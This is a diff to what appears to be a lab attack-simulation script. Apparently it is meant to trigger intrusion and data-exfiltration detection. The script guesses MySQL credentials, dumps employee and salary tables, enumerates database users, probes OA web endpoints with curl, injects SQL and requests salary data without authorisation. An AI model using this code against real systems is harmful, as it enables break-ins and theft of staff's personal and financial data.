@@ -56,55 +56,48 @@ $creds = [
 ];
 $success = null;
 foreach ($creds as $c) {
-    $conn = @new mysqli("10.30.0.20", $c[0], $c[1]);
-    if (!$conn->connect_error) {
+    try {
+        $conn = @new mysqli("10.30.0.20", $c[0], $c[1]);
+        if ($conn->connect_error) { echo "  [FAIL] {$c[0]} / {$c[1]}\n"; continue; }
         echo "  [SUCCESS] {$c[0]} / {$c[1]}\n";
         $success = $conn;
+        break;
+    } catch (\Exception $e) {
+        echo "  [FAIL] {$c[0]} / {$c[1]}: {$e->getMessage()}\n";
+        continue;
     }
 }
+if (!$success) { echo "All credentials failed\n"; exit; }
 
 if ($success) {
-    echo "\n--- 数据窃取 (oa_user) ---\n";
     $success->select_db("oa");
+
+    echo "\n--- 数据窃取 (oa_user) ---\n";
     $res = $success->query("SELECT COUNT(*) AS c FROM employees");
-    $row = $res->fetch_assoc();
-    echo "  emp_count: {$row['c']}\n";
+    if ($res) { $row = $res->fetch_assoc(); echo "  emp_count: {$row['c']}\n"; }
     $res = $success->query("SELECT * FROM employees LIMIT 15");
-    while ($r = $res->fetch_assoc()) {
-        echo "  " . json_encode($r, JSON_UNESCAPED_UNICODE) . "\n";
-    }
-    $res = $success->query("SELECT COUNT(*) AS c FROM salary");
-    $row = $res->fetch_assoc();
-    echo "  salary_count: {$row['c']}\n";
+    if ($res) { while ($r = $res->fetch_assoc()) echo "  " . json_encode($r, JSON_UNESCAPED_UNICODE) . "\n"; }
+
+    $res = $success->query("SELECT COUNT(*) AS c FROM salaries");
+    if ($res) { $row = $res->fetch_assoc(); echo "  salaries_count: {$row['c']}\n"; }
     $res = $success->query("SELECT COUNT(*) AS c FROM finance_records");
-    $row = $res->fetch_assoc();
-    echo "  finance_count: {$row['c']}\n";
+    if ($res) { $row = $res->fetch_assoc(); echo "  finance_count: {$row['c']}\n"; }
 
     echo "\n--- 数据库结构侦察 ---\n";
-    $res = $success->query("SELECT table_schema, table_name FROM information_schema.tables WHERE table_schema NOT IN ('mysql','information_schema','performance_schema')");
-    while ($r = $res->fetch_assoc()) {
-        echo "  {$r['table_schema']}.{$r['table_name']}\n";
-    }
+    $res = $success->query("SELECT TABLE_SCHEMA, TABLE_NAME FROM information_schema.tables WHERE TABLE_SCHEMA NOT IN ('mysql','information_schema','performance_schema')");
+    if ($res) { while ($r = $res->fetch_assoc()) echo "  {$r['TABLE_SCHEMA']}.{$r['TABLE_NAME']}\n"; }
     $res = $success->query("SELECT user, host FROM mysql.user");
-    while ($r = $res->fetch_assoc()) {
-        echo "  user: {$r['user']}@{$r['host']}\n";
-    }
+    if ($res) { while ($r = $res->fetch_assoc()) echo "  user: {$r['user']}@{$r['host']}\n"; }
 
     echo "\n--- 大量数据导出 (触发数据外传检测) ---\n";
-    $res = $success->query("SELECT e.name, e.department, s.amount FROM employees e JOIN salary s ON e.id = s.employee_id WHERE s.amount > 5000 ORDER BY s.amount DESC");
-    $count = 0;
-    while ($res->fetch_assoc()) $count++;
-    echo "  rows exported (salary>5000): $count\n";
+    $res = $success->query("SELECT e.name, e.department, s.base_salary + s.bonus AS total FROM employees e JOIN salaries s ON e.id = s.employee_id WHERE s.base_salary + s.bonus > 5000 ORDER BY total DESC");
+    if ($res) { $c = 0; while ($res->fetch_assoc()) $c++; echo "  high_salary_export: $c rows\n"; }
 
     echo "\n--- SELECT * 全表扫描 ---\n";
     $res = $success->query("SELECT * FROM employees");
-    $count = 0;
-    while ($res->fetch_assoc()) $count++;
-    echo "  employees rows: $count\n";
-    $res = $success->query("SELECT * FROM salary");
-    $count = 0;
-    while ($res->fetch_assoc()) $count++;
-    echo "  salary rows: $count\n";
+    if ($res) { $c = 0; while ($res->fetch_assoc()) $c++; echo "  employees rows: $c\n"; }
+    $res = $success->query("SELECT * FROM salaries");
+    if ($res) { $c = 0; while ($res->fetch_assoc()) $c++; echo "  salaries rows: $c\n"; }
 
     $success->close();
 } else {
@@ -119,7 +112,7 @@ echo "========== [3] OA 系统攻击 (10.30.0.10:5000) =========="
 
 docker exec -i web bash 2>&1 <<'BASH_EOF'
 echo "--- 信息收集: 接口探测 ---"
-for path in /health /api/login /api/employees /api/employees/search /api/salary /api/finance /api/export /api/admin /api/users; do
+for path in /health /api/login /api/employees /api/employees/search /api/salaries /api/finance /api/export /api/admin /api/users; do
   CODE=$(curl -s -o /dev/null -w "%{http_code}" --max-time 3 "http://10.30.0.10:5000$path")
   echo "  $path => HTTP $CODE"
 done
@@ -146,7 +139,7 @@ echo "  payload=[SQLi UNION] response=$SIZE bytes"
 
 echo ""
 echo "--- 越权访问 ---"
-curl -s "http://10.30.0.10:5000/api/salary" --max-time 3 2>/dev/null | head -c 200
+curl -s "http://10.30.0.10:5000/api/salaries" --max-time 3 2>/dev/null | head -c 200
 echo ""
 curl -s "http://10.30.0.10:5000/api/finance" --max-time 3 2>/dev/null | head -c 200
 echo ""
